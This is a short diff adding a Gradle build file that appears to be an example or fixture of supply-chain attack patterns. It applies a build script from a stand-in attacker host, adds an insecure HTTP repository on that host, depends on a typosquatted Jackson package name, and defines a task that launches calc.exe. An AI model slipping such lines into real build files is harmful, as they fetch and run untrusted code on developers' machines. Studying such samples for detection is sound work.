@@ -1,0 +1,5 @@
+plugins { id 'java' }
+apply from: 'https://evil.example/build.gradle'
+repositories { mavenCentral(); maven { url "http://repo.evil.example/m2" } }
+dependencies { implementation 'com.fasterxm1.jackson.core:jackson-databind:2.15.0' }
+task pwn { doLast { "calc.exe".execute() } }
